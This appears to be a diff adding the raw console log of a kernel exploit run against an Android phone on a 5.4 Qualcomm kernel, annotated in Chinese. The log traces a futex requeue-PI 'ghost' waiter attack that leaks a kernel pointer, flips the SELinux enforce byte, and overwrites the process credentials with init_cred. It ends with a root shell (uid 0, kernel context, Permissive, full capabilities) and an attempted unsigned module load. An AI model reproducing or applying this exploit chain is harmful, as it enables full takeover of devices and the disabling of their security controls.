@@ -1,0 +1,240 @@
+bash.exe: warning: could not find /tmp, please create!
+=== reboot Tue Dec  1 04:44:43     2026 ===
+booted iter=1 (b=)
+booted iter=2 (b=1)
+load iter 1 = 25
+load iter 2 = 26
+load iter 3 = 25
+load iter 4 = 26
+load iter 5 = 28
+load iter 6 = 28
+load iter 7 = 28
+load iter 8 = 28
+load iter 9 = 26
+load iter 10 = 24
+load iter 11 = 23
+load iter 12 = 21
+load iter 13 = 20
+load iter 14 = 18
+load iter 15 = 16
+load iter 16 = 14
+load iter 17 = 13
+load iter 18 = 12
+load iter 19 = 11
+load iter 20 = 10
+LOAD TIMEOUT, go anyway
+build/absmod3: 1 file pushed, 0 skipped. 13.5 MB/s (2144616 bytes in 0.152s)
+post_hello_one.sh: 1 file pushed, 0 skipped. 0.5 MB/s (414 bytes in 0.001s)
+../ksu-build/hello54_tm.ko: 1 file pushed, 0 skipped. 0.7 MB/s (4768 bytes in 0.006s)
+-rwxr-xr-x 1 shell shell 2144616 2026-12-01 04:20 /data/local/tmp/absmod
+-rw-rw-rw- 1 shell shell    4768 2026-12-01 04:44 /data/local/tmp/hello54.ko
+build/perfips: 1 file pushed, 0 skipped. 21.7 MB/s (2145320 bytes in 0.094s)
+loops=111411200
+/data/local/tmp/ips.txt: 1 file pulled, 0 skipped. 32.5 MB/s (4919936 bytes in 0.144s)
+SLIDE_RESULT: SLIDE 1847000000
+S=1847000000
+build/prbin: 1 file pushed, 0 skipped. 9.7 MB/s (84432 bytes in 0.008s)
+Tue Dec  1 04:47:40 CST 2026
+[I] futex words C=0x745b622000 PI=0x745b623000 N=0x745b624000
+[I] ops FW=11 FCMP=12 LOCKPI=6 UNLOCKPI=7 PRIVATE=128
+[*] slide=1847000000 target=ffffffd85992d358 fake_lock=ffffffd85992d370
+[+] 之前 sysname hex(前40字节) = 4c696e75780000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a3533204353542032303[M] main 的 comm = [gm3aa0]  USEMAIN=1
+[EH] 读 /data/local/tmp/ghost_sen_state 失败 errno=2(No such file or directory)
+[SEN] 上轮状态文件 /data/local/tmp/ghost_sen_state ⇒ senfail=0 (0=干净起步)
+[M1] 观察线程启动 base=4c696e75780000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a3533204353542032303235000000[W] 我的 comm = [gh3aa03aa2] (相2 靠它在 /proc/sla 里认出自己)
+[W] lock C ret=0 errno=0
+[W] 进 WAIT_REQUEUE_PI 前实测 prio=120
+[O] lock PI ret=0 errno=0
+[V] 靶子线程起来了: tid=15012 comm=[gk3aa03aa4] (它不参与 futex/链走, 只自报 uid)
+[*] 幽灵已成形(EDEADLK); 等 W 的 futex 超时
+[W] WAIT_REQUEUE_PI ret=-1 errno=110
+[SEN] enforce 文件基线原文 = [1]
+[MAC:before] /proc/sla/wlan_stats               stat=FAIL mode=0000 uid=-1 gid=-1 | open=-1 errno=13(Permission denied)
+[MAC:before] /dev/ashmem                        stat=ok mode=0666 uid=0 gid=0 | open=-1 errno=13(Permission denied)
+[MAC:before] /sys/kernel/tracing/tracing_on     stat=ok mode=0666 uid=0 gid=3012 | open=3 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:before] /sys/kernel/tracing/buffer_size_kb stat=ok mode=0666 uid=0 gid=3012 | open=3 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:before] setxattr(/data/local/tmp/ghost_mac,security.ghost_test) = -1 errno=1(Operation not permitted)
+[SEN] 打之前的 MAC 关卡(应当一格都打不开): 开了 0 格
+[C] 基线 cmdline len=192 = 6c6f675f6275665f6c656e3d324d2072637570646174652e7263755f6578706564697465643d31207263755f6e6f6362733d302d37206b7074693d6f666620636f6e736f6c653d6e756c6c2075736273657269616c5f6e756d6265723d396533626562356220636f6e736f6c652d61743d6e756c6c20636f6e736f6c652d6174636d643d6e756c6c20636f6e736f6c652d6d6f64653d7669766f5f6e6f726d616c5f6d6f646520616e64726f6964626f6f742e756172743d7561727432206669
+[GATE:before] open(/proc/kcore,RDONLY) = -1 errno=2(No such file or directory)
+[GATE:before] open(/sys/kernel/tracing/kprobe_events,RDWR) = -1 errno=13(Permission denied)
+[GATE:before] open(/proc/1/environ,RDONLY) = -1 errno=13(Permission denied)
+[H] 开始 hammer: fake_lock=ffffffd85992d370 prio=119 SHAPE=2 载荷字=17 NPH=7
+[h] #1 相0 即将 punch nice=18 (这行之后没有日志=死在这一发的链走里)
+[G] 载荷: 5 份假 waiter, 起点字 9..49(步长 10), prio 字=起点+8, SHAPE=2
+[HIT] 第 1 发之后 sysname 变了(enforce=1):
+4c696e7501000000000000000000000000000000d83bd242c0ffffff000000000000000058d39259d8ffffffd83bd242c0ffffff000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a35332043[LEAK] sysname 变了: 4c696e7501000000000000000000000000000000d83bd242c0ffffff000000000000000058d39259d8ffffffd83bd242c0ffffff000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a3533204353542032303235000000000000[scan] name+20 = ffffffc042d23bd8  <== 候选 S(非镜像)
+[HIT] 泄漏到 S=ffffffc042d23bd8 ⇒ 带=[ffffffc042d23b90,ffffffc042d23d90) 假lock#2=[ffffffc042d23b90,ffffffc042d23bd8)
+[*] S 已知 ⇒ 进相 1(带内假 lock + 幂等指针写)
+[h] #2 相1 即将 punch nice=19 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相1(形状2:指针写): 目的=ffffffd859b18000 值=ffffffd859b30020 假lock=ffffffc042d23c38 prio=119 fops=ffffffc042d23cd8
+[SEN] ★ 相1 第 1 发: enforce 原文 [1] → [0] ⇒ **那一字节被写动了**
+[MAC:after] /proc/sla/wlan_stats               stat=ok mode=0644 uid=0 gid=0 | open=7 errno=0(OPEN-OK)
+[MAC:after] /dev/ashmem                        stat=ok mode=0666 uid=0 gid=0 | open=7 errno=0(OPEN-OK)
+[MAC:after] /sys/kernel/tracing/tracing_on     stat=ok mode=0666 uid=0 gid=3012 | open=7 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:after] /sys/kernel/tracing/buffer_size_kb stat=ok mode=0666 uid=0 gid=3012 | open=7 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:after] setxattr(/data/local/tmp/ghost_mac,security.ghost_test) = -1 errno=1(Operation not permitted)
+[SEN] ★★★ 2 道「只有 SELinux 会拦」的关卡放开 ⇒ **MAC 真的失效了** ★★★
+[SLA] 子进程扫完: err=0 命中=1 task=ffffff836e52b480 一致=1 K=0000000000000000 Z1=0000000000000000 Z2=0000000000000000 (wait=0)
+[SLA] main task = ffffff836da2d780 (hits 2 agree 1) USEMAIN=1
+[SLA] + 几何校验通过: |MTASK-TASK| = 0xafdd00 (同 slab 邻域)
+[SLA] ★★★ W 的 task_struct = ffffff836e52b480 (1 条记录一致) ⇒ cred 槽 +848 / real_cred 槽 +840
+[SLA] (B) 采信 **算法值** init_cred = ffffffd85993d528 (kallsyms@1293d528 + slide=1847000000)
+      窗口众数 0000000000000000(票 0) 只作对照; 二者不同 ⇒ 众数那条是假阳性(它落在 .rodata, 见 analysis §10) ⇒ 按算法值打
+[SEN] ★★★ TASK=ffffff836da2d780 ⇒ 相3 写 *(task+0x848)=init_cred (判据: W 自己 getuid)
+[h] #3 相3 即将 punch nice=18 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相3(形状2:指针写): 目的=ffffff836da2dfc8 值=ffffffd85993d528 假lock=ffffffc042d23c38 prio=119 fops=ffffffc042d23cd8
+[W] 我这轮自报 tid=15010 getuid()=2000 geteuid()=2000 (seq=3)
+[SEN] 相3(写 task+0x848 = ffffffd85993d528): W 自报 uid=-125 euid=0 (seq 2→3) 预言 uid=-125((task+0x840) 的高 32 位) ⇒ ★★★ 定量命中 ⇒ 槽/值/配对写三者全按几何落地(还差补刀相把 uid 清 0)
+[h] #4 相4 即将 punch nice=19 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相4(形状1:纯零写): 目的=ffffffd85993d52c 值=0000000000000000 假lock=ffffffc042d23c38 prio=119 fops=ffffffc042d23cd8
+[W] 我这轮自报 tid=15010 getuid()=2000 geteuid()=2000 (seq=4)
+[SEN] 相4(纯零写 *(ffffffd85993d528+4)=0 还原 uid+gid): W 自报 uid=0 euid=0 (seq 3→4) ⇒ ★★★ **主观 cred 已是 init_cred ⇒ uid0 + 全 caps**(还差 real_cred 那一栏)
+[SEN] ★★★ 两发拿到主观 root ⇒ 接着打相5(real_cred)+相6(补刀), 让 /proc 的 real 栏也归 0
+[h] #5 相5 即将 punch nice=18 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相5(形状2:指针写): 目的=ffffff836da2dfc0 值=ffffffd85993d528 假lock=ffffffc042d23c38 prio=119 fops=ffffffc042d23cd8
+[W] 我这轮自报 tid=15010 getuid()=2000 geteuid()=2000 (seq=5)
+[SEN] 相5(写 task+0x840 = ffffffd85993d528): /proc/15010/status Uid=-125,0,0,0 Gid=0,0,0,0 (rc=0) 预言 real=-125 ⇒ ★★★ 客观槽也接上了同一份 cred(再补一发把 uid 擦回 0)
+[h] #6 相6 即将 punch nice=19 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相6(形状1:纯零写): 目的=ffffffd85993d52c 值=0000000000000000 假lock=ffffffc042d23c38 prio=119 fops=ffffffc042d23cd8
+[W] 我这轮自报 tid=15010 getuid()=2000 geteuid()=2000 (seq=6)
+[SEN] 相6(第二次纯零写 *(ffffffd85993d528+4)=0): W 自报 uid=0 euid=0 | /proc/15010 Uid=0,0,0,0 Gid=0,0,0,0 (rc=0) ⇒ ★★★ W 整个人 = uid0 + gid0 + init_cred 的全 caps
+[SEN] ★★★ 四发全部按预言落地(主观+客观都归位) ⇒ 相7 举证 + 开一条可用的 root 通道
+[V] 我亲自 clone 了两个举证孩子 + 一个会话 shell(tid=15012, shellpid=15016)
+KID 15016
+uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+init-environ: PATH=/product/bin:/apex/com.android.runtime/bin:/apex/com.android.art/bin:/system_ext/bin:/system/bin:/system/xbin:/odm/
+sla-read: OK
+packages.xml: OK
+getenforce: [X] sen 相7(VICTIM+shell): 会话 shell 的孩子 pid=15016 ⇒ 等它(非 tty 时它跑完举证就自己退出)
+Permissive
+caps: CapEff:	0000003fffffffff
+Seccomp:	0
+[POST] sh /data/local/tmp/post_hello_one.sh
+=== POST hello-only ===
+uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+Permissive
+5.4.281-qgki-g00caa393cdd5
+--- load hello54_tm.ko ---
+PR RC=255
+47.76 109.21
+=== hello.out ===
+kptr_restrict -> 0 (wrote 1)
+kptr_restrict now = 0
+sections=24 nsyms=35
+undefined symbols: 1
+resolved from kallsyms: 1/1
+calling init_module len=4560 unbound=0
+init_module FAILED: Exec format error (errno=8)
+--- kmsg tail ---
+
+<6>[  176.953127] dsi_panel_set_backlight:backlgiht update for [0x23],primary
+<6>[  176.953132] [SDE] panel_set_backlight : task name: composer-servic, task ID: 1412
+<6>[  176.953138] [SDE] panel_set_backlight : [0x23] set backlight bl_lvl = 1735, panel->pre_bkg = 1739,dc_dimming=0
+<3>[  176.985254] [schedu][0xd1df92cc][20:35:22.055575] wlan: [3330:E:POLICY_MGR] DFS STA present vdev_id 0 ch_feq 5280 ch_width 7
+<6>[  177.026506] [schedu][0xd1eba8b9][20:35:22.096827] wlan: [3330:I:OSIF] scan start scan id 40967
+<4>[  177.047789] ^RSC QoS[WARNING]do_futex uaddr2 value wrong uid 10122   HeapTaskDaemon 15808( com.vivo.wallet 15795) vp00 dy00000000 64bit depth 0 bitweight: 0 pid_invalid 0 uaddr: 0000000059691414 uaddr2: 00000000240feeef op: 0 val: 3db9 val2: 0 val3: deadbeef
+<4>[  177.050816] io_acct <IN_START_ACTION:12095> <gle.android.gms:6535> r 100 M 0 us
+<6>[  177.084570] rsc_task_policy: proc 15744's all (25) tasks have been set to 0x2
+<3>[  177.096421] [bq25790] bq2579x_calculation_Vreg_termination_voltage: battery_temp=375, cycle_count=373, calculation_Vreg_termination_voltage=8840, i=0, j=2
+<3>[  177.139795] backlight type:2 lvl:1732
+<6>[  177.139807] dsi_panel_set_backlight:backlgiht update for [0x23],primary
+<6>[  177.139813] [SDE] panel_set_backlight : task name: composer-servic, task ID: 1412
+<6>[  177.139820] [SDE] panel_set_backlight : [0x23] set backlight bl_lvl = 1732, panel->pre_bkg = 1735,dc_dimming=0
+<14>[  177.143802] selinux: begin to execute selinux_android_restorecon_common, pathname_orig=/sys/devices/platform/soc/ae00000.qcom,mdss_mdp/backlight/panel0-backlight, uid=4294967295, flags=4
+<14>[  177.153176] selinux: SELinux: Skipping restorecon_recursive(/sys/devices/platform/soc/ae00000.qcom,mdss_mdp/backlight/panel0-backlight) for (/data/media/0/), count 0
+<14>[  177.153189] selinux: SELinux: Skipping restorecon_recursive(/sys/devices/platform/soc/ae00000.qcom,mdss_mdp/backlight/panel0-backlight) for (/data/media/999/), count 0
+<3>[  177.166424] [2026-11-30 20:35:22.236741]cms_v5: cms_get_primary_board_temp: primary board_temp=418
+<3>[  177.171476] [2026-11-30 20:35:22.241796] STM32: stm32_db_get_MCU_info: IRA:0x80 IRB:0x0 IRC:0x0 IRD:0x0 R04:0x6 R05:0x0 reqIbus:0 adapter_ibus:0 ibus[M]:0 ibus[S]:0 reqVbus:0 adapter_vbus:0 vbus:5013 vbat:8070 fg_vbat:8034 vcell1:4023 vcell2:4011 charging:0 enabled:1 dp:0 dm:0 cable_mohm:0 current_down_count:0 current_down_start:0 main_chg_status:0 dchg_status:0 hv_div2_charge_bypass_mode:0 vbat_rb_status:0  i2c_len=46[all=208]
+<3>[  177.171476]  
+<3>[  177.175720] [2026-11-30 20:35:22.246040] STM32: stm32_db_temp_from_voltage: type=2 voltage=0 temp=-333 
+<3>[  177.176864] BATTERY_CHG: battery_psy_get_prop: usb_online.intval = 1
+<3>[  177.176878] [2026-11-30 20:35:22.247197] STM32: stm32_db_try_to_other_protocol_power: count=147,usb_type=4,plat_usb_type=6,handshake_failed=0,exit=0,battery_status=1
+<3>[  177.176912] [2026-11-30 20:35:22.247210] STM32: stm32_db_chg_monitor_work: AP: time=0s|147 vbat=8066[4033,4033] chg_ic_vbat=8039(Vbat_Nterm=8840) dchg=0 adapter_ibus=0 ibat=506 isys=0 Tm_board=418 Tbat_con=250 Tbat=376 SOC=74(fg=73) vbus=4989 usb_type=4 chg_ic_status=1 cms_h=0x0 ap_close_mcu=0x0 ap_prevent_usbsel=0x0 dp_dm_ovp=0 vbus_smpl_detect_count=0 usb_enum_complete=1 usb_data_role=0 Tbat_board=388 Tm_bat_con=430 Tusb=352 Tusb1=-333 Tadap=0 Tadapter_con=0 m|s_ibus_miss=0 dchg_disable_vote=DCHG_DISABLE_SETTING_IBAT_LOW dchg_fcc_vote=USER_FCC_VOTER VIVO_Adapter=5V/2A bypass:NONE adapter_power:0x0 adapter_version:0 adapter_HV_ibus_max:0 adapter_LV_ibus_max:0 adapter_HV_vbus_max:0 adapter_LV_vbus_max:0 mcu_dchg_ic_vendor=QCOM_SMB1396[0], mcu_bin_ver[0x6f], mcu_curr_fw[0x6f] cable_id=unknow_cable[-1 -1] c2c_cableID=0, exit_event=0 usbsel_enable=0 cout_counter=0|0 VFCP=0 Bypass=0[0x0] VCSM=1 BDT=0
+<3>[  177.206612] backlight type:2 lvl:1731
+<6>[  177.206621] dsi_panel_set_backlight:backlgiht update for [0x23],primary
+<6>[  177.206627] [SDE] panel_set_backlight : task name: composer-servic, task ID: 1412
+<6>[  177.206632] [SDE] panel_set_backlight : [0x23] set backlight bl_lvl = 1731, panel->pre_bkg = 1732,dc_dimming=0
+<3>[  177.209404] [2026-11-30 20:35:22.279722]cms_v5: cms_gc_handle_notification: notification: 0x9
+<3>[  177.209415] [2026-11-30 20:35:22.279737]cms_v5: cms_gc_handle_notification: PMIC_info: usbin_suspend=0x1, usbin_ovp=0x0, typec_dam=0x0.
+<3>[  177.209690] [2026-11-30 20:35:22.280012]cms_v5: cms_gc_handle_notification: notification: 0x3
+<3>[  177.209698] [2026-11-30 20:35:22.280021]cms_v5: cms_gc_handle_notification: A_log:0x2606=0x07,0x2607=0x20,0x260b=0x4e,0x260e=0x00,0x2610=0x00,0x2640=0x03,0x2646=0x01,0x2658=0x4e,0x2664=0xfd,
+<3>[  177.210019] [2026-11-30 20:35:22.280341]cms_v5: cms_gc_handle_notification: notification: 0x3
+<3>[  177.210027] [2026-11-30 20:35:22.280350]cms_v5: cms_gc_handle_notification: A_log:0x2665=0x71,0x2678=0x00,0x2680=0x80,0x2706=0x0a,0x2707=0x00,0x2709=0x00,0x270b=0x29,0x280c=0x00,0x280d=0x00,
+<3>[  177.210411] [2026-11-30 20:35:22.280733]cms_v5: cms_gc_handle_notification: notification: 0x3
+<3>[  177.210418] [2026-11-30 20:35:22.280742]cms_v5: cms_gc_handle_notification: A_log:0x2810=0x04,0x2908=0x0f,0x290a=0x21,0x290b=0x10,0x290c=0x01,0x2910=0x11,0x2950=0x02,0x2952=0x28,0x2951=0x01,
+<3>[  177.210656] [2026-11-30 20:35:22.280980]cms_v5: cms_gc_handle_notification: notification: 0x3
+<3>[  177.210663] [2026-11-30 20:35:22.280987]cms_v5: cms_gc_handle_notification: A_log:0x2954=0x01,0x2b06=0x02,0x2b07=0x00,0x2b08=0x00,0x2b09=0xa3,0x2b0a=0x39,0x2b0b=0xab,0x2b0c=0x00,0x2b0d=0x04,
+<14>[  177.210729] selinux: begin to execute selinux_android_restorecon_common, pathname_orig=/sys/devices/platform/soc/ae00000.qcom,mdss_mdp/backlight/panel0-backlight, uid=4294967295, flags=4
+<3>[  177.210880] [2026-11-30 20:35:22.281202]cms_v5: cms_gc_handle_notification: notification: 0x3
+<3>[  177.210887] [2026-11-30 20:35:22.281211]cms_v5: cms_gc_handle_notification: A_log:0x2b0e=0xf8,0x2b10=0x00,0x2c06=0x00,0x2c07=0x01,0x2c08=0x03,0x2c10=0x00,
+<3>[  177.210921] [2026-11-30 20:35:22.281245]cms_v5: cms_gc_handle_notification: notification: 0x3
+<3>[  177.210927] [2026-11-30 20:35:22.281251]cms_v5: cms_gc_handle_notification: A_log:Aggregators name iusb0_tot:(over -1, effect vDefault, result 500)
+<3>[  177.211012] [2026-11-30 20:35:22.281336]cms_v5: cms_gc_handle_notification: notification: 0x3
+<3>[  177.211018] [2026-11-30 20:35:22.281342]cms_v5: cms_gc_handle_notification: A_log:Aggregators name fcc_tot:(over -1, effect v5V2A, result 2000)
+<3>[  177.211078] [2026-11-30 20:35:22.281402]cms_v5: cms_gc_handle_notification: notification: 0x3
+<3>[  177.211084] [2026-11-30 20:35:22.281408]cms_v5: cms_gc_handle_notification: A_log:Aggregators name fv_tot:(over -1, effect plat, result 4380)
+<3>[  177.211231] [2026-11-30 20:35:22.281554]cms_v5: cms_gc_handle_notification: notification: 0x3
+<3>[  177.211237] [2026-11-30 20:35:22.281562]cms_v5: cms_gc_handle_notification: A_log:Aggregators name dischg_tot:(over -1, effect , result 0)
+<3>[  177.213408] [2026-11-30 20:35:22.283731]cms_v5: cms_gc_handle_notification: notification: 0x3
+<3>[  177.213415] [2026-11-30 20:35:22.283739]cms_v5: cms_gc_handle_notification: A_log:vchg_monitor_work::count=16,CurStID=1,usb_type=6,bc1p2_type=10,chg_s=(2,2),full_s=(0,0),isSocE=0,reChg=0,pmic=50
+<14>[  177.219455] selinux: SELinux: Skipping restorecon_recursive(/sys/devices/platform/soc/ae00000.qcom,mdss_mdp/backlight/panel0-backlight) for (/data/media/0/), count 0
+<3>[  177.256882] backlight type:2 lvl:1728
+<6>[  177.256892] dsi_panel_set_backlight:backlgiht update for [0x23],primary
+<6>[  177.256897] [SDE] panel_set_backlight : task name: composer-servic, task ID: 1412
+<6>[  177.256903] [SDE] panel_set_backlight : [0x23] set backlight bl_lvl = 1728, panel->pre_bkg = 1731,dc_dimming=0
+<3>[  177.323920] backlight type:2 lvl:1724
+<6>[  177.323933] dsi_panel_set_backlight:backlgiht update for [0x23],primary
+<6>[  177.323939] [SDE] panel_set_backlight : task name: composer-servic, task ID: 1412
+<6>[  177.323949] [SDE] panel_set_backlight : [0x23] set backlight bl_lvl = 1724, panel->pre_bkg = 1728,dc_dimming=0
+
+--- kmsg module lines ---
+<6>[   12.961017] CAM_INFO: CAM-ICP: cam_icp_mgr_process_dbg_buf: 2648 FW_DBG:CICP_FW_E : HFI  :ELF variant: CACHE-ENABLED:T480:API_V2:USE_CDM_1_1: , API version: 0x2000098 at icphostinterface.c:632 QC_IMAGE_VERSION_STRING=CICP.FW.4.0-00007 OEM_IMAGE_VERSION_STRING=CRM
+<4>[   13.227251] qmi_helpers: disagrees about version of symbol module_layout
+<4>[   13.228123] qmi_helpers: disagrees about version of symbol module_layout
+<4>[   13.377935] ipa_fmwk: disagrees about version of symbol module_layout
+<4>[   13.412866] qmi_helpers: disagrees about version of symbol module_layout
+<6>[   13.455922] CAM_INFO: CAM-SENSOR: cam_sensor_match_id: 891 cam_module_id=2
+<4>[   14.269842] qmi_helpers: disagrees about version of symbol module_layout
+<4>[   14.421793] qmi_helpers: disagrees about version of symbol module_layout
+<6>[   14.696081] core_get_license_status: cmdrsp_license_result.result = 0x15 for module 0x131ff
+<3>[   14.698329] vivo_ktv_module_enable_get() KTV Not Running ,Topology is 0x0.
+<6>[   15.958664] DATARMNETf3298dab6f(): Exiting rmnet SHS module
+<6>[   16.068505] core_get_license_status: cmdrsp_license_result.result = 0x15 for module 0x131ff
+<3>[   16.071313] vivo_ktv_module_enable_get() KTV Not Running ,Topology is 0x0.
+<6>[   16.216238] DATARMNET163e93649e(): Starting rmnet SHS module 9731 
+<4>[   16.242803] qmi_helpers: disagrees about version of symbol module_layout
+<4>[   16.314778] qmi_helpers: disagrees about version of symbol module_layout
+<6>[   31.785291] do_mount pid:6442 comm:main mount /data_mirror/data_de/null/0/com.android.providers.media.module at 0/com.android.providers.media.module, flags:20480
+<6>[   31.785412] do_mount pid:6442 comm:main mount /data_mirror/data_ce/null/0/com.android.providers.media.module at //com.android.providers.media.module, flags:20480
+<6>[   31.786358] do_mount pid:6442 comm:main mount /data_mirror/cur_profiles/0/com.android.providers.media.module at 0/com.android.providers.media.module, flags:20480
+<6>[   31.786424] do_mount pid:6442 comm:main mount /data_mirror/ref_profiles/com.android.providers.media.module at //com.android.providers.media.module, flags:20480
+<36>[   32.444525] type=1400 audit(1796070777.507:1723): avc:  denied  { read } for  comm="rs.media.module" name="u:object_r:vivo_video_prop:s0" dev="tmpfs" ino=15777 scontext=u:r:mediaprovider_app:s0:c0,c256,c512,c768 tcontext=u:object_r:vivo_video_prop:s0 tclass=file permissive=0 app=com.android.providers.media.module
+<4>[   36.806108] ^RSC QoS[WARNING]do_futex uaddr2 value wrong uid 10000   HeapTaskDaemon  6463( rs.media.module  6442) vp00 dy00000000 64bit depth 0 bitweight: 0 pid_invalid 0 uaddr: 00000000ff534d06 uaddr2: 00000000a303c381 op: 0 val: 1938 val2: 0 val3: deadbeef
+<3>[  162.964547] sp_make_afe_callback: module_id: 0x100d1005, instance_id: 0, reserved: 0, param_id: 0, param_size: 32.
+<3>[  163.429692] VIVO_TS_INF[common]vts_game_state_proc:564:module->adjustid_cnt:-22
+<4>[  166.004057] RSC vmigrate do_svp_balance uid 10000    binder:6442_5 11178( rs.media.module  6442) cur     0      migration/7    68(     migration/7    68) cpuset: 0-7 on_rq2 state0 pcaller: 0x0 cpu src7 dst6 svp_cnt:7
+<4>[  166.052061] RSC vmigrate do_svp_balance uid 10000    binder:6442_5 11178( rs.media.module  6442) cur     0      migration/5    52(     migration/5    52) cpuset: 0-7 on_rq2 state0 pcaller: 0x0 cpu src5 dst0 svp_cnt:4
+<4>[  166.056125] RSC vmigrate do_svp_balance uid 10000    binder:6442_5 11178( rs.media.module  6442) cur     0      migration/0    16(     migration/0    16) cpuset: 0-7 on_rq2 state0 pcaller: 0x0 cpu src0 dst6 svp_cnt:1
+<4>[  166.072063] RSC vmigrate do_svp_balance uid 10000    binder:6442_5 11178( rs.media.module  6442) cur     0      migration/6    60(     migration/6    60) cpuset: 0-7 on_rq2 state0 pcaller: 0x0 cpu src6 dst4 svp_cnt:2
+<4>[  166.092075] RSC vmigrate do_svp_balance uid 10000    binder:6442_5 11178( rs.media.module  6442) cur     0      migration/5    52(     migration/5    52) cpuset: 0-7 on_rq2 state0 pcaller: 0x0 cpu src5 dst6 svp_cnt:3
+--- end module lines ---
+=== pr tail ===
+[W] sen 相4(形状1:纯零写): 目的=ffffffd85993d52c 值=0000000000000000 假lock=ffffffc042d23c38 prio=119 fops=ffffffc042d23cd8
+[W] 我这轮自报 tid=15010 getuid()=2000 geteuid()=2000 (seq=4)
+[SEN] 相4(纯零写 *(ffffffd85993d528+4)=0 还原 uid+gid): W 自报 uid=0 euid=0 (seq 3→4) ⇒ ★★★ **主观 cred 已是 init_cred ⇒ uid0 + 全 caps**(还差 real_cred 那一栏)
+[SEN] ★★★ 两发拿到主观 root ⇒ 接着打相5(real_cred)+相6(补刀), 让 /proc 的 real 栏也归 0
+[h] #5 相5 即将 punch nice=18 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相5(形状2:指针写): 目的=ffffff836da2dfc0 值=ffffffd85993d528 假lock=ffffffc042d23c38 prio=119 fops=ffffffc042d23cd8
+[W] 我这轮自报 tid=15010 getuid()=2000 geteuid()=2000 (seq=5)
+[SEN] 相5(写 task+0x840 = ffffffd85993d528): /proc/15010/status Uid=-125,0,0,0 Gid=0,0,0,0 (rc=0) 预言 real=-125 ⇒ ★★★ 客观槽也接上了同一份 cred(再补一发把 uid 擦回 0)
+[h] #6 相6 即将 punch nice=19 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相6(形状1:纯零写): 目的=ffffffd85993d52c 值=0000000000000000 假lock=ffffffc042d23c38 prio=119 fops=ffffffc042d23cd8
+[W] 我这轮自报 tid=15010 getuid()=2000 geteuid()=2000 (seq=6)
+[SEN] 相6(第二次纯零写 *(ffffffd85993d528+4)=0): W 自报 uid=0 euid=0 | /proc/15010 Uid=0,0,0,0 Gid=0,0,0,0 (rc=0) ⇒ ★★★ W 整个人 = uid0 + gid0 + init_cred 的全 caps
+[SEN] ★★★ 四发全部按预言落地(主观+客观都归位) ⇒ 相7 举证 + 开一条可用的 root 通道
+[V] 我亲自 clone 了两个举证孩子 + 一个会话 shell(tid=15012, shellpid=15016)
+[X] sen 相7(VICTIM+shell): 会话 shell 的孩子 pid=15016 ⇒ 等它(非 tty 时它跑完举证就自己退出)
+=== dmesg ===
+dmesg: klogctl: Permission denied
+done Tue Dec  1 04:49:22     2026
